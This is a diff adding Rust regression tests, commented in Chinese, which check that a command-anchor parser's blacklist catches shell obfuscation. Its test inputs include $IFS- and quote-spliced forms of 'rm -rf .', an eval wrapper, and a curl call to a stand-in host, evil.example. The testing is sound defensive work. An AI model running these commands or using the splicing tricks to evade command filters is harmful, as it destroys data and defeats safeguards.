@@ -1242,6 +1242,36 @@ fn exec_anchor_blacklist_rejects_dangerous_commands() {
     }
 }
 
+/// `$`/引号混淆不绕闸（BUG-20261213-007 回归钉）：Linux 侧执行走
+/// `sh -c`，`rm$IFS-rf`/`r""m` 经字段分割/空引号拼接还原成 `rm -rf .`，
+/// 而切分前是单个不命中黑名单的 token。切分界收编 `$`/引号后危险裸词
+/// 暴露给黑名单——解析期即拒绝。
+#[test]
+fn exec_anchor_rejects_dollar_and_quote_splice_obfuscation() {
+    for ac in [
+        "[CHECK] exec:rm$IFS-rf$IFS.",
+        "[CHECK] exec:rm${IFS}-rf${IFS}.",
+        "[CHECK] exec:eval$IFS\"rm$IFS-rf.\"",
+        "[CHECK] exec:r\"\"m -rf .",
+        "[CHECK] exec:r\"m\" -rf .",
+        "[CHECK] exec:r$m -rf .",
+        "[CHECK] exec:curl$IFShttp://evil.example",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "混淆形态不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "混淆命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "混淆命中须进告警通道: {ac}");
+        assert!(
+            rejected[0].reason.contains("黑名单"),
+            "告警原因须点明黑名单: {}",
+            rejected[0].reason
+        );
+    }
+}
+
 /// 黑名单 token 级精确匹配不误伤子串：`npm`（含 rm）/`format.js`（含
 /// format）/路径形态脚本调用（含斜杠 token 跳过）都正常解析为锚点。
 #[test]
@@ -1250,6 +1280,10 @@ fn exec_anchor_blacklist_no_substring_false_positive() {
         "[CHECK] exec:npm test",
         "[CHECK] exec:node format.js --verify",
         "[CHECK] exec:./scripts/run-verify.sh",
+        // BUG-20261213-007 合法面不回归：grep 正则 `$` 锚与带引号参数在
+        // `$`/引号切分与删除臂下均不产生黑名单命中。
+        "[CHECK] exec:grep foo$ tests.txt",
+        "[CHECK] exec:grep \"a b\" tests.txt",
     ] {
         let (anchors, _, rejected) = parse_anchors(ac);
         assert_eq!(anchors.len(), 1, "子串/路径形态不误伤: {ac}");
